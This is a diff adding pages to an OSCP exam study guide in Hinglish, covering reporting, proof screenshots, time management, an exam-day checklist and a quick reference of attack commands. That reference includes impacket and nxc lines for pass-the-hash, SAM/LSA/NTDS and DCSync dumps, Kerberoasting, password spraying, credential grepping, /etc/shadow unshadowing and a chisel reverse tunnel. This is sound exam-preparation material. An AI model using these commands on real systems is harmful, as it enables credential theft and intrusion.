@@ -1,0 +1,907 @@
+<h2 id="ref-18-reporting-documentation">18. REPORTING &amp; DOCUMENTATION (report likhna)</h2>
+<blockquote>
+<p><strong>Official proof ka rule:</strong> har <code>local.txt</code> / <code>proof.txt</code> ko uski <strong>original location</strong> se ek <strong>interactive shell</strong> me <code>cat</code> ya <code>type</code> se dikhana hai, aur usi screenshot me target ka IP address bhi dikhna chahiye — <code>ip addr</code>, <code>ifconfig</code> ya <code>ipconfig</code> se. Web-based shell proof-file submission ke liye valid nahi hai.</p>
+</blockquote>
+<blockquote>
+<p><strong>Control-panel ka rule:</strong> har mila hua <code>local.txt</code> / <code>proof.txt</code> value exam control panel me submit karo, <strong>attack window khatm hone se pehle</strong>.</p>
+</blockquote>
+<details id="ref-18-1-screenshot-requirements-never-fail-on-this">
+<summary>📸 18.1 Screenshot Requirements --- Is Par Kabhi Fail Mat Hona</summary>
+<p><code>[REPORT:PROOF] [EVIDENCE:PACKET]</code></p>
+<pre class="ref-code"><code class="language-bash"># ── LINUX PROOF SCREENSHOT ──
+# Ek command jo required pair ke saath useful context bhi capture karta hai:
+hostname; id; ip -4 addr show scope global | grep 'inet '; pwd; ls -l &lt;exact path from control panel / where you found it&gt;; cat &lt;exact path from control panel / where you found it&gt;
+# YA (zyada readable):
+echo "=== HOSTNAME ===" &amp;&amp; hostname
+echo "=== USER ===" &amp;&amp; id &amp;&amp; whoami
+echo "=== IP ===" &amp;&amp; ip -4 addr show scope global | grep 'inet '
+echo "=== PROOF ===" &amp;&amp; ls -l &lt;exact path from control panel / where you found it&gt;; cat &lt;exact path from control panel / where you found it&gt;
+
+# ── WINDOWS PROOF SCREENSHOT ──
+echo === HOSTNAME === &amp;&amp; hostname
+echo === USER === &amp;&amp; whoami
+echo === IP === &amp;&amp; ipconfig | findstr /I "IPv4"
+echo === PROOF === &amp;&amp; dir &lt;exact path from control panel / where you found it&gt; &amp;&amp; type &lt;exact path from control panel / where you found it&gt;
+
+# ── SCREENSHOT ME KYA DIKHNA CHAHIYE ──
+# REQUIRED: poora proof.txt/local.txt contents ORIGINAL path se cat/type se padha hua
+# (woh path pehle ls/dir se confirm karo; control panel / jahan mila wahan ka exact path use karo)
+# REQUIRED: target IP ip addr/ifconfig/ipconfig se USI readable screenshot me
+# REQUIRED: interactive target shell me chalao (PowerShell Core/PSSession count hona chahiye — bharosa karne se pehle current Exam Guide se confirm karo)
+# Optional context: hostname + whoami/id + maujooda directory
+# FILENAME (Bank, verbatim): TARGET_local_YYYYMMDD-HHMMZ.png — TARGET target host/IP hai, local/proof flag ki kind hai, stamp UTC hai Z suffix ke saath. Har flag ke liye ek file: usi flag ka doosra shot NAYA timestamp leta hai, pehle ko kabhi overwrite nahi karta.
+
+# ── SAATH-SAATH SCREENSHOTS LETE RAHO ──
+# Aakhir tak mat ruko — har major step ka screenshot lo:
+# - Shuru ke nmap results
+# - Service version jisne exploit tak pahunchaya
+# - Exploit chalta hua
+# - Shuru ka shell (whoami)
+# - Use ki gayi privesc technique
+# - Root/Admin proof
+</code></pre>
+</details>
+<details id="ref-18-2-proof-file-locations">
+<summary>📄 18.2 Proof File Locations (proof file kahan milti hai)</summary>
+<p><code>[REPORT:PROOF]</code></p>
+<pre class="ref-code"><code># Path PEHLE confirm karo: ls -l /root/proof.txt /home/*/proof.txt 2>/dev/null; dir C:\Users\*\Desktop\proof.txt — phir jahan mila wahan ka exact path use karo (non-root / non-Administrator shell kahin aur land karta hai).
+LINUX:
+  User flag: /home/USERNAME/local.txt
+  Root flag: /root/proof.txt
+
+WINDOWS:
+  User flag: C:\Users\USERNAME\Desktop\local.txt
+  Admin flag: C:\Users\Administrator\Desktop\proof.txt
+
+ZARURI:
+  - Path ko cat/type karne se pehle ls / dir se PEHLE confirm karo — neeche wale paths aam
+    locations hain, koi promise nahi. Exam Control Panel / jahan mila wahan ka exact path use karo;
+    AD machines par objective path control panel se aata hai, in defaults se nahi.
+  - Target par maujood exact ORIGINAL flag path use karo; proof ke liye use copy/download mat karo
+  - Flags milte hi control panel me submit karo
+  - Memory par bharosa mat karo — turant notes me copy/paste karo
+  - Agar access denied hai, to exact path, identity aur ACL verify karo; ek guess se success/failure mat samjho
+  - Stand-alone machines par dono flags points dete hain — local.txt skip mat karo
+  - On AD machines, do NOT infer points from local.txt/proof.txt; follow the exact objectives and values shown in the Exam Control Panel
+  
+STAND-ALONE MACHINE KE POINTS:
+  - Shuru ka access / local.txt objective = 10 pts
+  - Privilege escalation / proof.txt objective = +10 pts
+  - Poori complete stand-alone machine = 20 pts
+  - AD set scoring alag hai: machine #1 = 10, machine #2 = 10, machine #3 = 20 (kul 40)
+  - Har attack step, command aur relevant output document karo; kam documentation se credit kam ya khatm ho sakta hai
+</code></pre>
+</details>
+<details id="ref-18-3-note-taking-template-use-per-machine">
+<summary>📝 18.3 Har Target Ke Fast Live Notes</summary>
+<p><code>[EVIDENCE:PACKET] [OUTPUT:TRIAGE]</code></p>
+<pre class="ref-code"><code class="language-text">TARGET: IP / hostname / role
+STATUS: scanning | foothold | local | root/SYSTEM | documented
+
+OPEN SERVICES: port/proto → service/version → faisla-kun note
+CREDENTIAL/MATERIAL: principal → type → source → prove kiya scope
+ATTACK PATH: observation → hypothesis → faisla-kun command → result
+FOOTHOLD: vector → exact command/request → mila user/session
+PRIVESC: prerequisite → validation → trigger → mili identity
+EVIDENCE: flags submit kiye / screenshots / exploit URL / modified code
+LAST PROGRESS: <time> / NEXT ROTATION CHECK: <time>
+</code></pre>
+<h3>Paanch-line live-note rule</h3>
+<pre class="ref-code"><code class="language-text">OBSERVED:
+COMMAND / REQUEST:
+SIGNAL / ERROR:
+YE KYA PROVE KARTA HAI:
+AGLA FAISLA-KUN TEST:
+</code></pre>
+<p>Attack karte waqt commands, provenance (cheez kahan se aayi), decisive output aur reasoning likho. Saaf-suthri polished prose report phase ke liye bacha kar rakho.</p>
+</details>
+
+<details id="ref-18-4-oscp-report-structure">
+<summary>📊 18.4 Report Structure — Reproducible, Ordered, Bina Confusion Ke</summary>
+<p><code>[REPORT:PROOF] [EVIDENCE:PACKET]</code></p>
+<ol>
+<li>High-level summary.</li>
+<li>Chhoti si methodology aur relevant tools.</li>
+<li>Har target ke liye ek section, control-panel wale order me: identity → enumeration → initial access → post-exploitation → privilege escalation → official proof.</li>
+<li>Appendix sirf wahan jahan kaam ka ho: modified exploit code, chune hue outputs, supporting material.</li>
+</ol>
+<p>Bina badla hua public exploit: source URL sambhalo/do. Modified exploit: badla hua code, original URL, relevant shellcode command sambhalo aur changes samjhao.</p>
+<pre class="ref-code"><code class="language-text">UPLOAD SE PEHLE
+[ ] target sections, IPs aur report order control panel ke against check kiye
+[ ] compromise sirf report se reproducible hai
+[ ] official proof screenshots readable hain
+[ ] proof screenshots ka naam TARGET_local_YYYYMMDD-HHMMZ.png (har flag ke liye unique — kabhi overwrite nahi)
+[ ] PDF dobara khol kar check kiya
+[ ] PDF ka exact required filename
+[ ] Kali par unencrypted .7z banaya
+[ ] archive current size limit ke andar hai
+[ ] upload MD5 compare kiya
+[ ] final Submit File click kiya
+</code></pre>
+</details>
+
+<details id="ref-18-5-time-management-2026-rotation-strategy">
+<summary>⏱️ 18.5 Time Management — Evidence Ke Hisab Se Rotation</summary>
+<p><code>[TIME:ROTATE]</code></p>
+<p>Koi universal "AD pehle" ya "standalone pehle" strategy nahi hai: sabse mazboot evidence par kaam karo.</p>
+<h3>Shuruaat ke ~45 minute</h3>
+<ul>
+<li>Control-panel ke objectives/points padho.</li>
+<li>Har target par ek saaf full-TCP <strong>discovery</strong> chalao; map stable ho jaye to confirmed open ports ko fingerprint karo.</li>
+<li>Hostnames/vhosts record karo aur issued-credential AD checks shuru karo.</li>
+<li>Sabse mazboot signals chuno, apni favourite machines nahi.</li>
+</ul>
+<h3>Jab tak evidence behtar ho raha hai, wahin raho</h3>
+<pre class="ref-code"><code class="language-text">naya credential / file / share / source / config
+naya reachable host ya service
+naya privilege / writable privileged object
+naya AD edge / working primitive / validated exploit condition
+</code></pre>
+<p>Koi naya evidence nahi → failed hypothesis + wapas aane ki condition record karo → rotate karo. Ghadi ek safety rail hai, saaf dikhti progress chhodne ki wajah nahi.</p>
+<h3>Points turant bank karo</h3>
+<ol><li>Official screenshot.</li><li>Control-panel submission.</li><li>Exact exploit/privesc steps + source URLs.</li><li>Point/evidence board update karo.</li></ol>
+<h3>Jab proof bank ho jaye — aur ke peeche bhaagne se pehle use surakshit karo</h3>
+<p>1 Dec 2026 se scaled scoring hai (400/500 pass hai): raw totals sirf planning ke liye hain. Har machine try karo aur submit zaroor karo, chahe raw kam lage — raw total pass ki guarantee nahi hai.</p>
+<pre class="ref-code"><code class="language-text">[ ] har earned flag submit kiya
+[ ] har AD step objective value control panel me submit ki (sirf flags nahi)
+[ ] proof screenshots valid hain
+[ ] IP + poora flag visible hai
+[ ] proof original location se interactive shell se padha
+[ ] exploit/privesc steps reproducible hain
+[ ] modified exploit changes preserve kiye
+[ ] har counted screenshot access rehte hue dobara khola/readable hai
+</code></pre>
+<p>Break se pehle proof bank karo. Khaao, paani piyo aur aaram karo; ek hi command baar-baar chalana / output skip karna thakaan ke signals hain.</p>
+<h3>Output do baar padho</h3>
+<pre class="ref-code"><code class="language-text">1. Read summary + exact error/status.
+2. ERROR / FAIL / WARN / password / user / writable / service / path search karo.
+3. Hypothesis se compare karo.
+4. Tools badalne se pehle failing layer classify karo.
+</code></pre>
+</details>
+
+<hr/>
+<h2 id="ref-19-quick-reference">19. QUICK REFERENCE (jaldi dekhne ke liye)</h2>
+<blockquote><p>Ye sirf yaad dilane ke liye hai. Cockpit + Service Router hi primary exam navigation rehte hain.</p></blockquote>
+<details id="ref-19-1-ports-services-reference">
+<summary>🔌 19.1 Ports &amp; Services — Pehchanne Ke Liye Reference</summary>
+<pre class="ref-code"><code class="language-text">21 FTP          22 SSH          25 SMTP          53 DNS
+80/443 HTTP/S   88 Kerberos     111 RPCbind      135 MSRPC
+139/445 SMB     161 UDP SNMP    389/636 LDAP     1433 MSSQL
+1521 Oracle     2049 NFS        2375 Docker API  3268/3269 GC
+3306 MySQL      3389 RDP        5432 PostgreSQL  5985/5986 WinRM
+6379 Redis      8080/8443 Web   9200 Elasticsearch
+11211 Memcached 27017 MongoDB
+</code></pre>
+</details>
+<details id="ref-19-2-impacket-complete-toolkit">
+<summary>🛠️ 19.2 Impacket — Exam-Time Command Families</summary>
+<p>Jo version installed hai, uska <code>-h</code> jeetega agar syntax alag ho. Authentication ka matlab authorization/admin execution nahi hota.</p>
+<pre class="ref-code"><code class="language-bash"># EXECUTION — rights prove hone ke baad
+impacket-psexec  "$DOMAIN/$AUTH_USER@$TARGET"
+impacket-smbexec "$DOMAIN/$AUTH_USER@$TARGET"
+impacket-wmiexec "$DOMAIN/$AUTH_USER@$TARGET"
+impacket-atexec  "$DOMAIN/$AUTH_USER@$TARGET" 'whoami'
+
+# KERBEROS
+impacket-GetNPUsers "$DOMAIN/" -dc-ip "$DC_IP" -usersfile users.txt -request -no-pass
+impacket-GetUserSPNs "$DOMAIN/$AUTH_USER" -dc-ip "$DC_IP" -request
+impacket-getTGT "$DOMAIN/$AUTH_USER" -dc-ip "$DC_IP"   # -dc-ip ke bina DNS ko DC resolve karna padega; -k usi ccache ko use karta hai jo ye likhta hai
+impacket-getST "$DOMAIN/$AUTH_USER" -spn "cifs/$TARGET" -dc-ip "$DC_IP"
+
+# CREDENTIAL EXTRACTION — pehle [AD:SECRETS] padho
+impacket-secretsdump "$DOMAIN/$AUTH_USER@$TARGET"
+impacket-secretsdump -just-dc-user Administrator -dc-ip "$DC_IP" "$DOMAIN/$AUTH_USER@$DC"
+
+# ENUM / CLIENTS
+impacket-lookupsid "$DOMAIN/$AUTH_USER@$TARGET"
+impacket-rpcdump "$TARGET"
+impacket-smbclient "$DOMAIN/$AUTH_USER@$TARGET"
+impacket-mssqlclient "$DOMAIN/$AUTH_USER@$TARGET"
+
+# PASS-THE-HASH
+impacket-wmiexec -hashes ":$NTLM" "$DOMAIN/$AUTH_USER@$TARGET"
+
+# KERBEROS CACHE
+export KRB5CCNAME=/absolute/path/user.ccache
+impacket-wmiexec -k -no-pass "$DOMAIN/$AUTH_USER@$TARGET"
+</code></pre>
+</details>
+<details id="ref-19-3-nxc-full-reference">
+<summary>⚡ 19.3 nxc Full Reference</summary>
+<pre class="ref-code"><code class="language-bash"># ── SMB ──
+nxc smb $IP -u "$AUTH_USER" -p "$AUTH_PASS"
+nxc smb IP -u user -H NTLMHASH          # PtH
+# Lockout-aware validation: pehle ek known ya evidence-derived combination
+nxc smb "$TARGET" -u "$AUTH_USER" -p "$AUTH_PASS"
+# Agar policy known hai aur evidence shortlist ko justify karta hai, to blind spraying ke badle Credential Debt/Guard workflow use karo.
+nxc smb $IP -u "$AUTH_USER" -p "$AUTH_PASS" --shares      # Shares list karo
+nxc smb $IP -u "$AUTH_USER" -p "$AUTH_PASS" --sessions    # Active sessions
+nxc smb $IP -u "$AUTH_USER" -p "$AUTH_PASS" --users       # Domain users
+nxc smb $IP -u "$AUTH_USER" -p "$AUTH_PASS" --groups      # Domain groups
+nxc smb $IP -u "$AUTH_USER" -p "$AUTH_PASS" --computers   # Domain computers
+nxc smb $IP -u "$AUTH_USER" -p "$AUTH_PASS" --loggedon-users
+nxc smb $IP -u "$AUTH_USER" -p "$AUTH_PASS" --sam         # SAM dump karo — sirf local admin
+nxc smb $IP -u "$AUTH_USER" -p "$AUTH_PASS" --lsa         # LSA dump karo — sirf local admin
+nxc smb $IP -u "$AUTH_USER" -p "$AUTH_PASS" --ntds        # NTDS dump karo — sirf DC + DCSync rights (AD §9.0A.1 gate dekho)
+nxc smb $IP -u "$AUTH_USER" -p "$AUTH_PASS" -x 'whoami'   # cmd command chalao
+nxc smb $IP -u "$AUTH_USER" -p "$AUTH_PASS" -X 'Get-Process'  # PS command chalao
+nxc smb $IP -u "$AUTH_USER" -p "$AUTH_PASS" --local-auth  # Local account auth
+# Recovered local-admin hash pehle ek justified host par validate karo; sirf observed in-scope SMB targets / Credential Debt se expand karo.
+nxc smb "$TARGET" -u "$AUTH_USER" -H "$NTLM_HASH" --local-auth
+
+# ── WINRM ──
+nxc winrm $IP -u "$AUTH_USER" -p "$AUTH_PASS"
+nxc winrm $IP -u "$AUTH_USER" -p "$AUTH_PASS" -x 'whoami'
+
+# ── SSH ──
+nxc ssh $IP -u "$AUTH_USER" -p "$AUTH_PASS"
+# Sirf evidence-derived shortlist ek justified host ke against use karo
+[ -s "$SHORTLIST" ] && nxc ssh "$TARGET" -u root -p "$SHORTLIST"
+
+# ── MSSQL ──
+nxc mssql $IP -u "$AUTH_USER" -p "$AUTH_PASS" -q "SELECT @@version"
+nxc mssql $IP -u "$AUTH_USER" -p "$AUTH_PASS" --local-auth
+nxc mssql $IP -u "$AUTH_USER" -p "$AUTH_PASS" -x "whoami"  # xp_cmdshell
+
+# ── RDP ──
+nxc rdp $IP -u "$AUTH_USER" -p "$AUTH_PASS"
+# Pehle ek justified host validate karo; RDP broad-spray mat karo
+nxc rdp "$TARGET" -u "$AUTH_USER" -p "$AUTH_PASS"   # evidence-derived account, Administrator nahi (sabse zyada lockout risk — 03 §8.1 dekho)
+
+# ── OUTPUT SAMAJHNA ──
+# [+] GREEN  = Authentication safal
+# [-] RED    = Authentication asafal
+# [*] BLUE   = Jaankari
+# Pwn3d!    = Local admin / commands execute kar sakta hai
+</code></pre>
+</details>
+<details id="ref-19-4-essential-resources">
+<summary>🔗 19.4 Zaroori Resources</summary>
+<p><strong>FAQ ke hisab se online resources allowed hain (12 §22 dekho); AI/LLM chatbots allowed nahi hain — exam/reporting window ke dauraan <em>unhe</em> bilkul mat kholo.</strong> Links ke liye single source of truth, last-checked dates ke saath: <button type="button" onclick="openRef('ref-22-online-resources')">12-online-resources.html →</button>. Ye list uski chhoti exam-day copy hai (iske 16 links us file me nahi hain, isliye ise rakha gaya hai, delete nahi kiya gaya).</p>
+<pre class="ref-code"><code>PRIVILEGE ESCALATION:
+  GTFOBins (Linux):     <a data-pre-exam-only href="https://gtfobins.github.io" target="_blank" rel="noopener noreferrer">https://gtfobins.github.io ↗</a>
+  LOLBAS (Windows):     <a data-pre-exam-only href="https://lolbas-project.github.io" target="_blank" rel="noopener noreferrer">https://lolbas-project.github.io ↗</a>
+  WADComs (AD):         <a data-pre-exam-only href="https://wadcoms.github.io" target="_blank" rel="noopener noreferrer">https://wadcoms.github.io ↗</a>
+
+SHELLS &amp; PAYLOADS:
+  RevShells generator:  <a data-pre-exam-only href="https://www.revshells.com" target="_blank" rel="noopener noreferrer">https://www.revshells.com ↗</a>
+  PayloadsAllTheThings: <a data-pre-exam-only href="https://github.com/swisskyrepo/PayloadsAllTheThings" target="_blank" rel="noopener noreferrer">https://github.com/swisskyrepo/PayloadsAllTheThings ↗</a>
+
+EXPLOIT DATABASES:
+  ExploitDB:            <a data-pre-exam-only href="https://www.exploit-db.com" target="_blank" rel="noopener noreferrer">https://www.exploit-db.com ↗</a>
+  Packetstorm:          <a data-pre-exam-only href="https://packetstormsecurity.com" target="_blank" rel="noopener noreferrer">https://packetstormsecurity.com ↗</a>
+  NVD CVE:              <a data-pre-exam-only href="https://nvd.nist.gov/vuln/search" target="_blank" rel="noopener noreferrer">https://nvd.nist.gov/vuln/search ↗</a>
+
+HASH CRACKING:
+  Hashcat examples:     <a data-pre-exam-only href="https://hashcat.net/wiki/doku.php?id=example_hashes" target="_blank" rel="noopener noreferrer">https://hashcat.net/wiki/doku.php?id=example_hashes ↗</a>
+  CrackStation:         <a data-pre-exam-only href="https://crackstation.net" target="_blank" rel="noopener noreferrer">https://crackstation.net ↗</a>  (quick online check)
+  Hashes.com:           <a data-pre-exam-only href="https://hashes.com/en/decrypt/hash" target="_blank" rel="noopener noreferrer">https://hashes.com/en/decrypt/hash ↗</a>
+
+ENCODING/DECODING:
+  CyberChef:            <a data-pre-exam-only href="https://gchq.github.io/CyberChef" target="_blank" rel="noopener noreferrer">https://gchq.github.io/CyberChef ↗</a>
+  JWT decoder:          <a data-pre-exam-only href="https://jwt.io" target="_blank" rel="noopener noreferrer">https://jwt.io ↗</a>
+
+OSCP REFERENCE:
+  HackTricks:           <a data-pre-exam-only href="https://book.hacktricks.xyz" target="_blank" rel="noopener noreferrer">https://book.hacktricks.xyz ↗</a>
+  IppSec YouTube:       <a data-pre-exam-only href="https://www.youtube.com/@ippsec" target="_blank" rel="noopener noreferrer">https://www.youtube.com/@ippsec ↗</a>
+  S1ren OSCP guide:     <a data-pre-exam-only href="https://github.com/0xsyr0/OSCP" target="_blank" rel="noopener noreferrer">https://github.com/0xsyr0/OSCP ↗</a>
+  TJ Null List:         <a data-pre-exam-only href="https://docs.google.com/spreadsheets/d/1dwSMIAPIam0PuRBkCiDI88pU3yzrqqHkDtBngUHNCw8" target="_blank" rel="noopener noreferrer">https://docs.google.com/spreadsheets/d/1dwSMIAPIam0PuRBkCiDI88pU3yzrqqHkDtBngUHNCw8 ↗</a>
+
+AD REFERENCE:
+  AD Security:          <a data-pre-exam-only href="https://adsecurity.org" target="_blank" rel="noopener noreferrer">https://adsecurity.org ↗</a>
+  HackTricks AD:        <a data-pre-exam-only href="https://book.hacktricks.xyz/windows-hardening/active-directory-methodology" target="_blank" rel="noopener noreferrer">https://book.hacktricks.xyz/windows-hardening/active-directory-methodology ↗</a>
+  BloodHound queries:   <a data-pre-exam-only href="https://github.com/ly4k/BloodHound/" target="_blank" rel="noopener noreferrer">https://github.com/ly4k/BloodHound/ ↗</a>
+
+WORDLISTS:
+  SecLists:             <a data-pre-exam-only href="https://github.com/danielmiessler/SecLists" target="_blank" rel="noopener noreferrer">https://github.com/danielmiessler/SecLists ↗</a>
+  Assetnote:            <a data-pre-exam-only href="https://wordlists.assetnote.io" target="_blank" rel="noopener noreferrer">https://wordlists.assetnote.io ↗</a>
+
+OSCP EXAM GUIDE:
+  Official:             <a data-pre-exam-only href="https://help.offsec.com/hc/en-us/articles/360040165632-OSCP-Exam-Guide" target="_blank" rel="noopener noreferrer" title="OffSec guide — check live before submitting">Official OSCP+ Exam Guide ↗</a>
+</code></pre>
+</details>
+<details id="ref-19-5-one-liner-command-bank">
+<summary>⚡ 19.5 One-Liner Command Bank</summary>
+<pre class="ref-code"><code class="language-bash">#Git clone aur push ssh se : 
+# Git: apna host/repo use karo — koi lab host exam step nahi hai (private-lab lines hatayi gayi).
+
+#Ek file dhoondhna
+find / -type f \( -name local.txt -o -name proof.txt \) 2&gt;/dev/null   # OSCP flags local.txt/proof.txt hain, user.txt nahi (HTB naming)
+
+# mtu packet set karo
+sudo ifconfig tun0 mtu 1198
+
+# ── QUICK WINS ──
+# sudo turant check karo:
+sudo -l 2&gt;/dev/null
+
+# SUID turant dhoondho:
+find / -perm -4000 -type f 2&gt;/dev/null
+
+# World-writable dhoondho:
+find / -writable -type f 2&gt;/dev/null | grep -v proc | grep -v sys
+
+# Files me passwords dhoondho:
+grep -r "password\|passwd\|secret\|credential" /var/www/ 2&gt;/dev/null
+grep -r "password" /etc/ 2&gt;/dev/null | grep -v "#" | grep -v "Binary"
+
+# cron check karo:
+cat /etc/cron* /var/spool/cron/crontabs/* 2&gt;/dev/null | grep -v "^#"
+
+# capabilities check karo:
+getcap -r / 2&gt;/dev/null
+
+# Listening services check karo (internal):
+ss -tulnp | grep "127.0.0.1"
+netstat -antup | grep "127.0.0.1"
+
+# ssh keys check karo:
+find / -type f \( -name "id_rsa" -o -name "id_ecdsa" -o -name "id_ed25519" \) 2&gt;/dev/null
+
+# Cracking ke liye unshadow karo:
+unshadow /etc/passwd /etc/shadow &gt; /tmp/combined.txt
+
+# ── PORT FORWARDING ONE-LINERS ──
+# SSH local forward:
+ssh -L 8080:127.0.0.1:8080 -N user@PIVOT -i key
+
+# Chisel forward:
+./chisel client LHOST:8000 R:socks &amp;
+
+# Socat forward:
+socat TCP-LISTEN:8080,fork TCP:INTERNAL_IP:80 &amp;
+
+# ── SHELL UPGRADE ONE-LINER ──
+python3 -c 'import pty;pty.spawn("/bin/bash")' ; stty raw -echo ; fg
+
+# ── WINDOWS QUICK CHECKS ──
+# Saare privesc vectors ek shot me check karo:
+whoami /all
+net user
+systeminfo
+tasklist
+schtasks /query /fo csv
+reg query HKCU\SOFTWARE\Policies\Microsoft\Windows\Installer /v AlwaysInstallElevated 2&gt;nul
+reg query HKLM\SOFTWARE\Policies\Microsoft\Windows\Installer /v AlwaysInstallElevated 2&gt;nul   # one-shot triage hai, baseline nahi — 05 §1 wala baseline ise pehle se cover karta hai
+
+# Quick cred hunt karo:
+findstr /si "password" *.txt *.xml *.ini *.config 2&gt;nul
+dir /s /b *pass* *cred* *vnc* 2&gt;nul
+
+# ── AD QUICK WINS ──
+# Bina creds AS-REP roast:
+impacket-GetNPUsers DOMAIN/ -dc-ip IP -request -no-pass -usersfile users.txt
+
+# Creds ke saath Kerberoast:
+impacket-GetUserSPNs DOMAIN/user -dc-ip IP -request
+
+# Chhoti confirmed-user shortlist par ek-password validation:
+# Sirf lockout-aware: $USERS = evidence-derived shortlist; AUTH_PASS sirf session ke liye hai
+[ -s "$USERS" ] && nxc smb "$TARGET" -u "$USERS" -p "$AUTH_PASS" --continue-on-success
+
+# Agar DCSync proven hai, to pehle sirf required account collect karo:
+impacket-secretsdump -just-dc-user "$DCSYNC_USER" -dc-ip "$DC_IP" -outputfile "dcsync-$DCSYNC_USER" "$DOMAIN/$AUTH_USER@$DC
+</code></pre>
+</details>
+<hr/>
+<details id="ref-19-x-stuck-20-30-minutes-reset-procedure">
+<summary>★ 19.x 20--30 MINUTE SE ZYADA ATKE HO --- RESET PROCEDURE</summary>
+<p><code>[STUCK:RESET]</code></p>
+<pre class="ref-code"><code class="language-text">EXPLOIT KARNA BAND KARO
+      ↓
+FULL TCP PORTS?
+      ↓
+UDP?
+      ↓
+HOSTNAME / VHOST?
+      ↓
+MANUAL SERVICE ENUM?
+      ↓
+EXACT VERSION / BUILD?
+      ↓
+SOURCE / CONFIG / BACKUP?
+      ↓
+CREDENTIAL REUSE?
+      ↓
+INTERNAL-ONLY SERVICE?
+      ↓
+AUTOMATED PRIVESC?
+      ↓
+ACL / SUID / SERVICE / TASK?
+      ↓
+CVE PREREQUISITES?
+      ↓
+NAYI HYPOTHESIS
+</code></pre>
+<p>Agar tum 30 minute se wahi exploit path dohra rahe ho, to ruko aur kisi doosri layer ki enumeration karo.</p>
+</details>
+<h2 id="ref-20-exam-day-checklist">20. EXAM DAY CHECKLIST</h2>
+<details id="ref-20-1-before-the-exam-starts">
+<summary>🌅 20.1 Exam Shuru Hone Se Pehle</summary>
+<pre class="ref-code"><code>PEHLI RAAT:
+[ ] Kam se kam 7-8 ghante so — ye non-negotiable hai
+[ ] Khaana aur paani taiyaar karo
+[ ] VPN connection test karo
+[ ] Verify karo Kali VM sahi chal rahi hai
+[ ] AD reference files open (BloodHound ACL + AD Commands) — if blank, you copied only index.html → fix: copy the whole src/content/30-active-directory/ tree next to index.html (or use the built single file that inlines them) and re-open
+[ ] Check karo saare tools installed aur updated hain
+[ ] Apne notes / cheatsheet ek aakhri baar review karo
+[ ] tmux config set up karo
+[ ] Note-taking template taiyaar karo (6 machines ke liye copy: 3 AD + 3 standalone)
+[ ] Exam end time jaano aur breaks ke alarms lagao
+
+30 MINUTE PEHLE:
+[ ] Normal Internet + backup hotspot/power plan verify karo
+[ ] Exam VPN pack ki ummeed abhi mat karo — OffSec use exact exam start par bhejta hai
+[ ] Note-taking application kholo
+[ ] Burp Suite kholo
+[ ] tmux session start karo
+[ ] tun0 IP verify karo: ip a show tun0
+[ ] Check: export LHOST=$(ip -4 addr show tun0 | grep -oP '(?&lt;=inet\s)\d+(\.\d+){3}')
+[ ] proof.txt screenshot template taiyaar rakho
+[ ] Report template khula rakho
+[ ] AI chatbot workflows close/disable karo — AI/LLMs exam AUR reporting ke dauraan prohibited hain
+[ ] Exam instructions EK BAAR AUR padho
+[ ] Current OffSec Exam Guide/FAQ bookmark rakho
+</code></pre>
+</details>
+<details id="ref-20-2-first-30-minutes-the-blitz">
+<summary>🚀 20.2 Pehle 30 Minute --- The Blitz</summary>
+<pre class="ref-code"><code class="language-bash"># ── EXACT START PAR ──
+# OffSec exam-connection pack download/extract karo aur diye gaye OpenVPN config se connect karo.
+# Kisi target ko chhoone se pehle control panel padho.
+
+# ── SHURU KI ENUMERATION LAUNCH KARO ──
+# scope-ips.txt PEHLE banao — har line me ek in-scope IP, control panel se (e.g. printf '%s\n' 10.10.10.5 10.10.10.6 &gt; scope-ips.txt).
+test -s scope-ips.txt || echo "STOP: scope-ips.txt missing/empty — create it from the control panel before running the loops below"
+# Hosts ke ACROSS parallel theek hai; discovery trustworthy hone se pehle ek host par noisy scanners mat stack karo.
+while IFS= read -r IP; do
+  mkdir -p "$HOME/oscp/$IP"/{scans,loot,exploit,evidence}
+  sudo nmap -Pn -n -p- --open -T4 --max-retries 2 "$IP" -oA "$HOME/oscp/$IP/scans/tcp-all" &amp;
+done &lt; scope-ips.txt
+wait
+
+# Sirf confirmed opens ko fingerprint karo.
+while IFS= read -r IP; do
+  ports=$(awk -F/ '/^[0-9]+\/tcp[[:space:]]+open/{print $1}' "$HOME/oscp/$IP/scans/tcp-all.nmap" | paste -sd, -)
+  echo "[$IP] open TCP: $ports"
+  test -n "$ports" &amp;&amp; sudo nmap -Pn -n -sC -sV -p "$ports" "$IP" -oA "$HOME/oscp/$IP/scans/tcp-detail" &amp;
+done &lt; scope-ips.txt
+wait
+
+# Host suspiciously sparse hai? Us host ke against noisy kaam band karo aur discovery shaant tareeke se dobara chalao.
+
+# AutoRecon manual review ke baad ek unresolved target ke liye optional hai; use output padhne ki jagah mat lene do.
+# autorecon "$IP" --single-target --output "$HOME/oscp/$IP/autorecon"
+
+# ── JAB SCANS CHAL RAHE HON ──
+# Exam control panel dhyaan se padho:
+# - AD set ka username + password confirm karo jo tumhe issue hua hai
+# - Koi special instructions note karo
+# - Scoring breakdown note karo
+# - Control panel ka screenshot lo → control-panel-YYYYMMDD-HHMMZ.png (ek file, kabhi overwrite nahi)
+
+# ── OPEN PORTS KE HISAB SE PEHLE ACTIONS ──
+# AD creds pehle se issue hue → unse turant AD enum shuru karo
+# SMB har jagah open → nxc fingerprint chalao
+# Port 88 open → ye AD machine hai → DC IP note karo
+# Port 80 open → turant browse karo, gobuster chalao
+</code></pre>
+</details>
+<details id="ref-20-3-machine-priority-decision-tree">
+<summary>🎯 20.3 Machine Priority &amp; Decision Tree — evidence ke hisab se, raw points ke hisab se nahi (sirf raw-point priority — scaled scoring: har machine try karo, raw kam lage tab bhi submit karo)</summary>
+<pre class="ref-code"><code>Point units: src/data/point-units.json — AD set 40 = local 10 + proof 10 + DC 20; standalone 10 + 10. Raw totals are planning only (scaled scoring from 1 Dec 2026: 400/500 passes).
+
+STEP 1: MACHINE TYPES PEHCHANO
+  Port 88 (Kerberos) + Port 389 (LDAP) = DOMAIN CONTROLLER
+  445 wali multiple Windows machines, issued creds se entry = AD Set
+  Baaki sab = Standalone (har ek ke liye apna foothold chahiye)
+  BOF ek standalone ke low-priv vector ke roop me ho sakta hai — ye ab
+  guaranteed alag box nahi raha (Section 17 note dekho)
+
+STEP 2: ATTACK ORDER — SIGNAL KE HISAB SE CHUNO
+  Issued-credential AD enumeration turant chalao, lekin andha-dhund ghanton wahin mat lagao.
+  AD findings ko standalone findings se compare karo.
+
+  Jahan sabse saaf evidence mile wahan se shuru karo:
+    • valid credential → remote access / interesting share / BloodHound edge
+    • saaf dikhti vulnerable application/version, matching prerequisites ke saath
+    • exposed secret / writable path / file-read / command primitive
+
+  20–30 minute ke evidence blocks me kaam karo.
